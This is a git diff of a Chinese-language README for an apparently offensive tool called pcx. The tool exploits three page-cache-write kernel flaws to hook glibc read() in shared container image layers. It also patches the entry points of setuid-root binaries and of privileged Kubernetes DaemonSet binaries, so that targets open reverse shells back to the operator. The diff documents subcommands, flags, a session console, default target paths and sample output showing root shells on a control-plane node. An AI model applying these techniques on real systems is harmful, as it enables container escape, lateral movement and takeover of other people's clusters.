@@ -1,12 +1,26 @@
 # pcx
 
-容器间横向移动工具。只需要普通容器权限（默认配置，无挂载、无特权），利用 Dirty Wrap (CVE-2026-145930)、Copy Fail (CVE-2026-31431) 或 Dirty Frag (CVE-2026-43284) 即可横向移动到同一镜像层的其他容器，包括特权容器。原理是往页缓存里写数据，改掉共享镜像层里 glibc 的 `read()` 入口：同层容器下一次调用 `read()` 时会回连到工具，并在它自己的容器里启动一个 shell，原进程继续正常运行，服务不中断。
+容器间横向移动工具，同时保留了三个漏洞原本的本地提权用法。只需要普通容器权限（默认配置，无挂载、无特权），就能往共享镜像层的页缓存里写代码：
 
-目标容器不需要任何额外配置，只要和当前容器共用同一个镜像层，且宿主机满足上面三个漏洞之一。
+- **容器 / pod 之间**：改共享 libc 的 `read()` 入口，同一个镜像层的容器下一次调用 `read()` 时回连到工具，并在它自己的容器里启动一个 shell；原进程继续运行，服务不中断。
+- **Kubernetes**：改特权 DaemonSet（如 kube-proxy）在共享镜像层里会执行的二进制，等它以特权执行时回连。
+- **本地提权**：改当前环境里 setuid-root 可执行文件的入口点，拿到本机 / 本容器的 root shell。
+
+目标容器不需要挂载或额外权限，只要和当前容器共用同一个镜像层，且宿主机满足 Dirty Wrap (CVE-2026-145930)、Copy Fail (CVE-2026-31431) 或 Dirty Frag (CVE-2026-43284) 之一。
+
+## 子命令
+
+| 子命令 | 说明 |
+| --- | --- |
+| `probe` | 只读探测：当前环境（`[POD]` / `[NODE]` / `[NONE]`）、libc 布局、各写后端是否可用、k8s 目标二进制 |
+| `inject` | 容器间横向：在共享 libc 的 `read()` 入口装钩子，等同层容器回连 |
+| `restore` | 还原 `inject` 改过的 `read()` 入口和 cave |
+| `lpe` | 本地提权：覆盖 setuid-root ELF 的入口点 |
+| `k8s` | Kubernetes：覆盖特权 DaemonSet 会执行的二进制入口点 |
 
 ## 截图
 
-`./pcx probe` 只读检查当前容器的 libc：`read()` 入口长什么样、cave 空间够不够、几个写漏洞在宿主机上哪个能用。不写任何东西。
+`./pcx probe` 只读检查当前环境的 libc（`read()` 入口、cave 空间）和三个写后端哪个能用，不写任何东西；非 K8s 环境显示 `[NONE] not kubernetes`：
 
 ![probe](images/probe.png?v=3)
 
@@ -14,7 +28,7 @@
 
 ![sessions](images/sessions.png?v=2)
 
-管理端会自动读取每个会话的 Uid 和 CapEff，特权容器在日志和 list 里用红色 [PRIVILEGED] 标出：
+管理端会自动读取每个会话的 `Uid` 和 `CapEff`，特权容器在日志和 `list` 里用红色 `[PRIVILEGED]` 标出：
 
 ![privileged](images/privileged.png)
 
@@ -36,48 +50,60 @@ sh build.sh
 ./pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]
 ```
 
-- `probe`：只读探测 libc 布局和各后端是否可用（dirtywrap = CVE-2026-145930，afalg = CVE-2026-31431，dirtyfrag = CVE-2026-43284）。
-- `inject`：先起监听，再写入钩子并进入控制台。`--backend auto` 默认顺序 dirtywrap → afalg → dirtyfrag。`--max` 是同时保留的会话上限，超出的连接会被立刻关闭，不影响对方容器里的服务。
-- `restore`：把原始 `read()` 代码写回去，清零 cave。
-- `lpe`：原来三个漏洞的本地提权用法。找当前容器内可读的 setuid-root ELF（默认 /bin/su、/usr/bin/su、passwd、mount 等，或 `--target` 指定），把入口点前 34 字节改成 `setuid(0); execve("/bin/sh")` 并以 setuid 身份执行，得到 root shell；shell 退出后自动把原始字节写回并删除备份。`--no-exec` 只改页缓存不执行，`--restore` 手动还原。
-- `k8s`：针对 Kubernetes 特权 DaemonSet 的横向；把共享镜像层里特权组件会执行的二进制入口点改成反弹 shell，等它执行时连回管理端，退出时自动还原。详见下面 Kubernetes 一节。
+写后端：
 
-`inject` 的控制台命令：
+| 名称 | CVE | 说明 |
+| --- | --- | --- |
+| `dirtywrap` | CVE-2026-145930 (Dirty Wrap) | kTLS splice 页缓存写，任意长度/偏移 |
+| `afalg` | CVE-2026-31431 (Copy Fail) | AF_ALG authencesn 4 字节写 |
+| `dirtyfrag` | CVE-2026-43284 (Dirty Frag) | xfrm ESP 4 字节写，需要非特权 user/net namespace |
+
+`--backend auto` 的顺序是 dirtywrap → afalg → dirtyfrag。
+
+### inject
+
+先起监听，再把钩子写进共享 libc 并进入控制台。`--lhost` 不指定时自动探测当前容器/pod 的 IPv4，`--lport` 默认 4444。`--max` 是同时保留的会话上限，超出的连接会被立刻关闭，不影响对方容器里的服务。
+
+控制台命令：
 
 ```text
 list                 列出已回连的容器
 target <n|all>       切换目标
 exec <cmd>           发命令
 unhook               恢复原始 read() 代码、清零 cave
-quit                 退出（退出前自动还原 read() 代码）
+quit                 退出（退出前自动还原）
 ```
 
-`quit` / `exit`、Ctrl+C（SIGINT）和 SIGTERM 都会在退出前自动 `restore` 并删除备份；也可以先用 `unhook` 提前还原。
+`quit` / `exit`、Ctrl+C（SIGINT）和 SIGTERM 都会在退出前自动 restore 并删除备份。
 
-## Kubernetes（k8s）
+### lpe
 
-思路参考 [Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC](https://github.com/Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC)：特权 DaemonSet（kube-proxy、监控 agent、CNI 等）的镜像如果和你的 pod 共用镜像层，它周期执行的二进制就在共享 page cache 里。
+找当前容器内可读的 setuid-root ELF（默认 `/bin/su`、`/usr/bin/su`、`passwd`、`mount` 等，或 `--target` 指定），把入口点前 34 字节改成 `setuid(0); execve("/bin/sh")` 并以 setuid 身份执行，得到 root shell；shell 退出后自动把原始字节写回并删除备份。`--no-exec` 只改页缓存不执行，`--restore` 手动还原。
+
+### k8s
+
+针对 Kubernetes 特权 DaemonSet（kube-proxy、监控 agent、CNI 等）：它的镜像如果和你的 pod 共用镜像层，它周期执行的二进制就在共享 page cache 里。思路参考 [Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC](https://github.com/Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC)。
 
 ```sh
 ./pcx k8s [--target PATH]... [--backend auto|dirtywrap|afalg|dirtyfrag]
 ./pcx k8s --restore
 ```
 
-`--lhost` 不指定时自动探测当前容器/pod 的 IPv4（优先 `eth*` 等网卡），`--lport` 不指定时自动绑定一个空闲端口，日志里会打印实际使用的 `lhost`/`lport`；也可以显式指定。
-
-- `pcx probe` 会识别当前环境：在 K8s pod 里显示 `environment : kubernetes pod (namespace=... serviceaccount=present apiserver=...)` 并列出存在的 DaemonSet 目标；在 K8s 节点上（检测 kubelet / kubelet.conf / /var/lib/kubelet/config.yaml / static-pod manifests / admin.conf）显示 `kubernetes node`（控制面节点带 `(control-plane)`）并列出节点上的目标；普通容器/主机显示 `not kubernetes`。输出行用 `[POD]` / `[NODE]` / `[NONE]` 标签标明当前角色。
-
-节点上的 `probe` 输出示例（`[NODE]` 标记 + 节点上的目标二进制）：
-
-![probe-node](images/probe-node.png)
-- 默认目标：`/usr/sbin/ipset`、`/usr/sbin/nft`、`/usr/sbin/xtables-legacy-multi`、`/usr/sbin/xtables-nft-multi`（kube-proxy 按 ipvs / iptables 模式调用）；`--target` 可指定特权 DaemonSet 会执行的其他 ELF 二进制，可重复。
-- 做法是把目标 ELF 入口点前 247 字节改成反弹 shell stub（连接 `--lhost:--lport` 并发送 hostname 标签），特权 DaemonSet 下一次执行该二进制时以它的权限运行并连回；管理端照常显示会话和 `[PRIVILEGED]` 标记，支持 `list` / `target` / `exec` / `unhook`。
-- 三个写后端都可用，不依赖 AF_ALG（原项目用 Copy Fail，本机 algif_aead 被禁时可以走 dirtywrap / dirtyfrag）。
-- `quit` / `exit` / Ctrl+C 会自动恢复所有目标原始字节并删除备份；也可以 `--restore` 手动还原。
-- 前提：攻击容器的镜像需要和被攻击的特权 DaemonSet 共用含这些二进制的镜像层（例如都 `FROM` 同一个基础镜像）；目标是 ELF64 x86-64；kube-proxy 只有 ipvs 模式才调用 ipset，iptables 模式调用 xtables/nft，建议按集群实际调用传入 `--target`。
+- `--lhost` 不指定时自动探测当前容器/pod 的 IPv4（优先 `eth*` 等网卡），`--lport` 不指定时自动绑定一个空闲端口；日志会打印实际使用的 `lhost`/`lport`，也可以显式指定。
+- 默认目标：`/usr/sbin/ipset`、`/usr/sbin/nft`、`/usr/sbin/xtables-legacy-multi`、`/usr/sbin/xtables-nft-multi`（kube-proxy 按 ipvs / iptables 模式调用）；`--target` 可指定其他特权 DaemonSet 会执行的 ELF 二进制，可重复。
+- 做法是把目标 ELF 入口点前 247 字节改成反弹 shell stub（连接 `--lhost:--lport` 并发送 hostname 标签），特权 DaemonSet 下一次执行时以它的权限运行并连回；管理端照常显示会话和 `[PRIVILEGED]`，支持 `list` / `target` / `exec` / `unhook`。
+- 三个写后端都可用，不依赖 AF_ALG（原项目用 Copy Fail，本机 `algif_aead` 被禁时可以用 dirtywrap / dirtyfrag）。
+- `quit` / `exit` / Ctrl+C 自动恢复所有目标原始字节并删除备份；也可 `--restore` 手动还原。
+- 前提：攻击容器的镜像需要和被攻击的特权 DaemonSet 共用含这些二进制的镜像层（例如都 `FROM` 同一个基础镜像）；目标是 ELF64 x86-64；kube-proxy 只有 ipvs 模式调用 ipset，iptables 模式调用 xtables/nft，建议按集群实际调用传 `--target`。
 - 这里做的是入口点替换 + 反弹 shell；原项目那种挂载宿主盘写 marker 的静态 ELF payload 可以替换 `revshell.S` 或自行扩展。
 
-### 示例与等待触发
+`probe` 会识别当前环境并按角色打标签：K8s pod 里显示 `[POD] kubernetes pod`（namespace / serviceaccount / apiserver），K8s 节点上显示 `[NODE] kubernetes node`（kubelet / kubelet.conf / `/var/lib/kubelet/config.yaml` / static-pod manifests / admin.conf），普通容器显示 `[NONE] not kubernetes`。
+
+节点上的 `probe` 输出示例（`[NODE]` 标记和节点上的目标二进制）：
+
+![probe-node](images/probe-node.png)
+
+示例与等待触发：
 
 ```text
 # 在共享层里的 pod（或按需在节点上指定 --target）
@@ -92,7 +118,7 @@ pcx> list
 [*] sessions: 0
 
 # 此时没有回连是正常的：注入只是把入口点改掉，要等目标侧下一次执行它
-# （kube-proxy 同步 iptables、节点上的 nft/xtables 调用、Service/Endpoint 变化、定时任务等），
+# （kube-proxy 同步 iptables、节点上的 nft/xtables 调用、定时任务等），
 # 可能几秒，也可能要等几分钟。
 [mgr] SESSION 1 accepted container=lab-control-plane peer=10.244.0.1 (active=1/16)
 [lab-control-plane] *** PRIVILEGED CONTAINER *** uid=0 CapEff=0x1ffffffffff
@@ -109,21 +135,11 @@ pcx> quit
 [+] k8s targets restored (4/4); backup removed
 ```
 
-在节点上（`[NODE]`）直接跑时，默认目标里的 `/usr/sbin/...` 和 `/sbin/...` 会指向同一批文件，所以 `targets=6`、每个偏移出现两次（nft、xtables-legacy-multi、xtables-nft-multi 各两份）；命中后回连的是节点命名空间里的 root 进程（`lab-control-plane`、`uid=0 CapEff=0x1ffffffffff`），`exec whoami` 返回 `root`，`quit` 后 6/6 还原：
+在节点上（`[NODE]`）直接跑时，默认目标里的 `/usr/sbin/...` 和 `/sbin/...` 指向同一批文件，所以 `targets=6`、每个偏移出现两次（nft、xtables-legacy-multi、xtables-nft-multi 各两份）；命中后回连的是节点命名空间里的 root 进程（`lab-control-plane`、`uid=0 CapEff=0x1ffffffffff`），`exec whoami` 返回 `root`，`quit` 后 6/6 还原：
 
 ![k8s](images/k8s.png)
 
 **验证环境**：Kubernetes v1.31.0，containerd 1.7.18，节点 Debian 12。
-
-## 文件
-
-| 文件 | 说明 |
-| --- | --- |
-| `hook.S` | 写进 libc cave 的 `read()` 钩子（329 字节） |
-| `revshell.S` | k8s 模块的反向 shell stub（247 字节，入口点覆盖） |
-| `pcx.c` | 主程序：ELF 解析、prologue 识别、写后端、备份/恢复、会话管理 |
-| `dirtyfrag_write4.c/.h` | Dirty Frag (CVE-2026-43284) 的 xfrm ESP 4 字节页缓存写实现 |
-| `build.sh` | 用 `as` + `objcopy` 生成 `hook_blob.h`，再静态编译 |
 
 ## 说明
 
@@ -175,6 +191,16 @@ Ubuntu 24.04、glibc 2.39、Docker 29.1.3。从普通 uid 1000 容器注入，�
 另外用一个 `--privileged` 容器（root，`CapEff: 000001ffffffffff`）做目标测试：它同样在下一次 `read()` 时回连并被管理器接管（容器内出现 `/bin/sh` 子进程），`/svc_read` 继续输出。
 
 dirtyfrag 后端单独用干净镜像层测过：攻击容器 `--security-opt seccomp=unconfined`（uid 1000），两个默认配置目标容器跑 `/svc_read`；`inject --backend dirtyfrag` 完成 329 字节 blob 和 11 字节 prologue 写入，两个容器自动回连，`exec` 正常，`unhook` 用同一后端还原成功，两边 tick 持续输出。默认 seccomp 的容器里 `probe` 会把 dirtyfrag 标成 unavailable。
+
+## 文件
+
+| 文件 | 说明 |
+| --- | --- |
+| `hook.S` | 写进 libc cave 的 `read()` 钩子（364 字节） |
+| `revshell.S` | k8s 模块的反向 shell stub（247 字节，入口点覆盖） |
+| `pcx.c` | 主程序：ELF 解析、prologue 识别、写后端、备份/恢复、会话管理 |
+| `dirtyfrag_write4.c/.h` | Dirty Frag (CVE-2026-43284) 的 xfrm ESP 4 字节页缓存写实现 |
+| `build.sh` | 用 `as` + `objcopy` 生成 `hook_blob.h` / `revshell_blob.h`，再静态编译 |
 
 ## 致谢
 
